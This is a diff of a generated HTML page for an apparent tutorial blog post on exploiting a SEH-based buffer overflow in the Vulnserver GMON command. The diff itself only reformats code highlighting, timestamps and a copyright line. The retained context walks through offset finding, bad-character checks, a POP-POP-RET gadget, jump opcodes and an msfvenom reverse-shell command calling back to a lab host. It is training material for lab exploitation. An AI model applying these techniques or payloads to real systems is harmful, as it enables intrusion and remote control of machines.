@@ -142,13 +142,13 @@
 <p>The program has been stopped because of an exception: <code>Access Violation when writing to [00F60000]...</code></p>
 <p>If we scroll down to the bottom of the buffer content, then we find this:</p>
 <div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>__stack__
-00F5FFC8   <span class="m">41414141</span>  AAAA
-00F5FFCC   <span class="m">41414141</span>  AAAA  Pointer to next SEH record
-00F5FFD0   <span class="m">41414141</span>  AAAA  SE handler
-00F5FFD4   <span class="m">41414141</span>  AAAA
-00F5FFD8   <span class="m">41414141</span>  AAAA
-00F5FFDC   <span class="m">41414141</span>  AAAA
-00F5FFE0   <span class="m">41414141</span>  AAAA
+00F5FFC8<span class="w">   </span><span class="m">41414141</span><span class="w">  </span>AAAA
+00F5FFCC<span class="w">   </span><span class="m">41414141</span><span class="w">  </span>AAAA<span class="w">  </span>Pointer<span class="w"> </span>to<span class="w"> </span>next<span class="w"> </span>SEH<span class="w"> </span>record
+00F5FFD0<span class="w">   </span><span class="m">41414141</span><span class="w">  </span>AAAA<span class="w">  </span>SE<span class="w"> </span>handler
+00F5FFD4<span class="w">   </span><span class="m">41414141</span><span class="w">  </span>AAAA
+00F5FFD8<span class="w">   </span><span class="m">41414141</span><span class="w">  </span>AAAA
+00F5FFDC<span class="w">   </span><span class="m">41414141</span><span class="w">  </span>AAAA
+00F5FFE0<span class="w">   </span><span class="m">41414141</span><span class="w">  </span>AAAA
 </code></pre></div></div></div>
 <p>I've already spoilered you and told you this is a SEH-based buffer overflow, but this would be a dead giveaway.</p>
 <p>Press <code>&lt;Alt&gt;</code> + <code>&lt;S&gt;</code> in order to open the SEH chain window:</p>
@@ -172,7 +172,7 @@
 <p>This part is quite similar to what we did in TRUN in order to figure out the EIP overwrite offset. </p>
 <p>We have to figure out the offset between the start of our buffer and the overwritten SEH record.</p>
 <p>Create a unique byte pattern with the length of our AAAA buffer:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>msf-pattern_create -l <span class="m">4096</span>
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>msf-pattern_create<span class="w"> </span>-l<span class="w"> </span><span class="m">4096</span>
 </code></pre></div></div></div>
 <p>Plug it into our PoC:</p>
 <div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="ch">#!/usr/bin/env python3</span>
@@ -256,15 +256,15 @@
 <p>Run this script against the server.</p>
 <p>Once the server is in the crashed state, open the SEH chain window again with <code>&lt;Alt&gt;</code> + <code>&lt;S&gt;</code></p>
 <p><div class="breaker breaker-image"><div class="repairman"><img alt="SEH Chain offset" src="/assets/img/vulnserver_gmon_20_seh_offset.png"/></div></div></p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>SEH chain of thread 00000F2C
-Address    SE handler
---------   -----------------------
-00DDFFCC   6F45346F
-45336F45   *** CORRUPT ENTRY ***
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>SEH<span class="w"> </span>chain<span class="w"> </span>of<span class="w"> </span>thread<span class="w"> </span>00000F2C
+Address<span class="w">    </span>SE<span class="w"> </span>handler
+--------<span class="w">   </span>-----------------------
+00DDFFCC<span class="w">   </span>6F45346F
+45336F45<span class="w">   </span>***<span class="w"> </span>CORRUPT<span class="w"> </span>ENTRY<span class="w"> </span>***
 </code></pre></div></div></div>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>msf-pattern_offset -l <span class="m">4096</span> -q 6F45346F
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>msf-pattern_offset<span class="w"> </span>-l<span class="w"> </span><span class="m">4096</span><span class="w"> </span>-q<span class="w"> </span>6F45346F
 
-<span class="o">[</span>*<span class="o">]</span> Exact match at offset <span class="m">3553</span>
+<span class="o">[</span>*<span class="o">]</span><span class="w"> </span>Exact<span class="w"> </span>match<span class="w"> </span>at<span class="w"> </span>offset<span class="w"> </span><span class="m">3553</span>
 </code></pre></div></div></div>
 <p>Let us confirm that we control the SEH record with this offset:</p>
 <div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="ch">#!/usr/bin/env python3</span>
@@ -374,9 +374,9 @@ Address    SE handler
 <p>The buffer overflow still works, so we do not have any overflow breaking bad chars. Let us see if we find any other bad chars:</p>
 <div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="c1"># start of badchar test string on stack</span>
 __stack__
-0104F1F0   <span class="m">04030201</span>
+0104F1F0<span class="w">   </span><span class="m">04030201</span>
 </code></pre></div></div></div>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona compare -f Y:<span class="se">\b</span>adchars.bin -t raw -a 0104F1F0
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona<span class="w"> </span>compare<span class="w"> </span>-f<span class="w"> </span>Y:<span class="se">\b</span>adchars.bin<span class="w"> </span>-t<span class="w"> </span>raw<span class="w"> </span>-a<span class="w"> </span>0104F1F0
 </code></pre></div></div></div>
 <p><div class="breaker breaker-image"><div class="repairman"><img alt="Test string is unmodified" src="/assets/img/vulnserver_gmon_32_badchar_clear.png"/></div></div></p>
 <p>Looks like we are in the clear. Mona reports the badchar test string is unmodified on the stack.</p>
@@ -395,28 +395,28 @@ __stack__
 <p>Now, how do we move the ESP by those two steps?</p>
 <p>There are two basic stack operations:</p>
 <p><strong>PUSH</strong> (add) a value onto the top of the stack and move the stack pointer one position forward to match the new entry. Forward in this case means a 4 byte lower memory address. (ESP = ESP - 4)</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>PUSH &lt;<span class="nb">source</span> register/value&gt;
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>PUSH<span class="w"> </span>&lt;<span class="nb">source</span><span class="w"> </span>register/value&gt;
 </code></pre></div></div></div>
 <p><strong>POP</strong> (read and remove) a value from the top of the stack into a register. And move the stack pointer one position back to match the entry before the read/removed one. In this case this means a 4 byte higher memory address (ESP = ESP + 4).</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>POP &lt;target register&gt;
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>POP<span class="w"> </span>&lt;target<span class="w"> </span>register&gt;
 </code></pre></div></div></div>
 <p>Each of these two instructions will move the ESP (stack pointer), since the main purpose of the stack pointer is to keep track of the top of the stack. It can be a bit confusing that a PUSH would result in a lower ESP, but in x86 the stack grows from a high address towards a low address (grows downwards numerically). But in our debugger stack view it grows upwards.</p>
 <p>So a POP will move the ESP to a 4 Byte higher address (ESP = ESP + 4).</p>
 <p>If we can do two POP's and a RET, then we are golden.</p>
 <p>The target register for the POP instruction does not really matter to us. We are only interested in the indirect effect of moving the stack pointer (ESP).</p>
 <p>Since this is a very commonly used gadget, mona can find some PPR gadgets for us:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona seh
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona<span class="w"> </span>seh
 </code></pre></div></div></div>
 <p><div class="breaker breaker-image"><div class="repairman"><img alt="Mona finds PPR candidates" src="/assets/img/vulnserver_gmon_50_mona_ppr.png"/></div></div></p>
 <p>Important here is that SafeSEH should preferably be <code>False</code> and the address should not contain any of our found bad chars.</p>
 <p>The first address in the list fits these requirements:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>0x625010b4 : 
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>0x625010b4<span class="w"> </span>:<span class="w"> </span>
 
-  pop ebx 
-  pop ebp 
-  ret  
+<span class="w">  </span>pop<span class="w"> </span>ebx<span class="w"> </span>
+<span class="w">  </span>pop<span class="w"> </span>ebp<span class="w"> </span>
+<span class="w">  </span>ret<span class="w">  </span>
 
-<span class="p">|</span>  <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+<span class="p">|</span><span class="w">  </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
 </code></pre></div></div></div>
 <p>Let us test if it works:</p>
 <div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="ch">#!/usr/bin/env python3</span>
@@ -476,14 +476,14 @@ __stack__
 <p>In order to prevent that from happening we will have to perform a jump.</p>
 <p>There are three different jump types in x86: <strong>long</strong>, <strong>short</strong> and <strong>near</strong> jump</p>
 <p>A long jump won't fit in our 4 bytes, being 5 bytes long:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ msf-nasm_shell
- nasm &gt; 
- nasm &gt; jmp -8
- <span class="m">00000000</span>  E9F3FFFFFF        jmp 0xfffffff8
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>msf-nasm_shell
+<span class="w"> </span>nasm<span class="w"> </span>&gt;<span class="w"> </span>
+<span class="w"> </span>nasm<span class="w"> </span>&gt;<span class="w"> </span>jmp<span class="w"> </span>-8
+<span class="w"> </span><span class="m">00000000</span><span class="w">  </span>E9F3FFFFFF<span class="w">        </span>jmp<span class="w"> </span>0xfffffff8
 </code></pre></div></div></div>
 <p>A short jump fits though. It is only two bytes long:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code> nasm &gt; jmp <span class="nv">$-</span><span class="m">16</span>
- <span class="m">00000000</span>  EBEE              jmp short 0xfffffff0
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="w"> </span>nasm<span class="w"> </span>&gt;<span class="w"> </span>jmp<span class="w"> </span><span class="nv">$-</span><span class="m">16</span>
+<span class="w"> </span><span class="m">00000000</span><span class="w">  </span>EBEE<span class="w">              </span>jmp<span class="w"> </span>short<span class="w"> </span>0xfffffff0
 </code></pre></div></div></div>
 <p>Due to the limited range of a short jump we can only jump -126 bytes backwards. But we can just jump back a few bytes and from there perform a long jump.</p>
 <p>So let us jump back 16 bytes. That should be more than enough space for a long jump.</p>
@@ -545,10 +545,10 @@ __stack__
 <p>We should end up in the new 16 C's that we added as placeholder.</p>
 <h2 id="long-jump-to-the-buffer-start">Long Jump to the Buffer Start<a class="headerlink" href="#long-jump-to-the-buffer-start" title="Permanent link"> </a></h2>
 <p>The NSEH offset was 3549 bytes from the start of the buffer.</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="m">3549</span> - <span class="nv">16</span> <span class="o">=</span> <span class="m">3533</span>
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="m">3549</span><span class="w"> </span>-<span class="w"> </span><span class="nv">16</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="m">3533</span>
 </code></pre></div></div></div>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code> nasm &gt; jmp -3533
- <span class="m">00000000</span>  E92EF2FFFF        jmp 0xfffff233
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="w"> </span>nasm<span class="w"> </span>&gt;<span class="w"> </span>jmp<span class="w"> </span>-3533
+<span class="w"> </span><span class="m">00000000</span><span class="w">  </span>E92EF2FFFF<span class="w">        </span>jmp<span class="w"> </span>0xfffff233
 </code></pre></div></div></div>
 <div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="ch">#!/usr/bin/env python3</span>
 <span class="c1"># GMON - SEH based buffer overflow</span>
@@ -611,7 +611,7 @@ __stack__
 <h2 id="shellcode">Shellcode<a class="headerlink" href="#shellcode" title="Permanent link"> </a></h2>
 <p>Now that we have carved out enough space we can upload some shellcode. You can pop calc again like we did in TRUN, but I am skipping this step here and go straight for the reverse shell.</p>
 <p>Generate a reverse shell with msfvenom:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>msfvenom -p windows/shell_reverse_tcp <span class="nv">LHOST</span><span class="o">=</span><span class="m">10</span>.0.2.79 <span class="nv">LPORT</span><span class="o">=</span><span class="m">53</span> -f py -v payload -e x86/shikata_ga_nai -b <span class="s1">'\x00\x0A'</span> <span class="nv">EXITFUNC</span><span class="o">=</span>seh
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>msfvenom<span class="w"> </span>-p<span class="w"> </span>windows/shell_reverse_tcp<span class="w"> </span><span class="nv">LHOST</span><span class="o">=</span><span class="m">10</span>.0.2.79<span class="w"> </span><span class="nv">LPORT</span><span class="o">=</span><span class="m">53</span><span class="w"> </span>-f<span class="w"> </span>py<span class="w"> </span>-v<span class="w"> </span>payload<span class="w"> </span>-e<span class="w"> </span>x86/shikata_ga_nai<span class="w"> </span>-b<span class="w"> </span><span class="s1">'\x00\x0A'</span><span class="w"> </span><span class="nv">EXITFUNC</span><span class="o">=</span>seh
 </code></pre></div></div></div>
 <p>Please note that we use <code>EXITFUNC=seh</code> instead of <code>thread</code> this time.</p>
 <div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="ch">#!/usr/bin/env python3</span>
@@ -736,12 +736,12 @@ __stack__
                             </span>
                         </section>
                         <section class="article-meta-section">
-                            <span style="margin-right:1em;"><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Published:</strong> <time datetime="2021-09-14 16:01:00">September 14, 2021</time></span>
+                            <span style="margin-right:1em;"><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Published:</strong> <time datetime="2021-09-14 12:01:00-04:00">September 14, 2021</time></span>
                     
                         </section> 
                         <section class="article-meta-section">
                             
-                            <span><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Last Updated:</strong> <time datetime="2021-09-30 16:01:00">September 30, 2021</time></span>
+                            <span><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Last Updated:</strong> <time datetime="2021-09-30 12:01:00-04:00">September 30, 2021</time></span>
                         </section>
                     </div>
                 </article>
@@ -754,7 +754,7 @@ __stack__
     <!--<li><a href="/feed.xml"><i class="fas fa-fw fa-rss-square" aria-hidden="true"></i> Feed</a></li>-->
     <li><a href="https://twitter.com/cybercereals" rel="nofollow noopener noreferrer"><i class="fab fa-fw fa-twitter" aria-hidden="true"></i> Twitter</a></li>
 </ul>
-<div class="copyright-notice">© 2021 secoats</div>
+<div class="copyright-notice">© 2021-2026 secoats</div>
                     </div>
                 </footer>
             </div>
